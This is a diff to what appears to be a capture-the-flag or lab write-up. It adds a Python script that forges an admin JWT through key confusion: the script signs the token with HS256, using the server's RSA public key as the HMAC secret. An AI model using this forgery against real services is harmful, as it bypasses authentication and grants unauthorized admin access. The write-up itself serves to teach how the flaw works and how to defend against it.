@@ -26,6 +26,38 @@ the trailing newline of the PEM file. HMAC is byte-exact, so the signature
 comes out wrong. Sign with a Python script instead, reading the PEM file as
 raw bytes (`"rb"`).
 
+```python
+import base64, hashlib, hmac, json, time
+
+def b64url(data: bytes) -> str:
+    return base64.urlsafe_b64encode(data).rstrip(b"=").decode()
+
+# The RSA public key bytes ARE the HS256 secret here.
+# Read as raw bytes ("rb") so the trailing newline is kept.
+secret = open("public.pem", "rb").read()
+
+header = {"alg": "HS256", "typ": "JWT", "kid": "corp-rsa-1"}
+now = int(time.time())
+payload = {
+    "sub": "j.miller",
+    "name": "Jordan Miller",
+    "role": "admin",
+    "dept": "Engineering",
+    "challenge": 2,
+    "iat": now,
+    "exp": now + 900
+}
+
+signing_input = (
+    b64url(json.dumps(header, separators=(",", ":")).encode())
+    + "."
+    + b64url(json.dumps(payload, separators=(",", ":")).encode())
+)
+signature = hmac.new(secret, signing_input.encode(), hashlib.sha256).digest()
+token = signing_input + "." + b64url(signature)
+print(token)
+```
+
 ## Why it works
 
 The server confused two kinds of keys: it used a public key where a secret
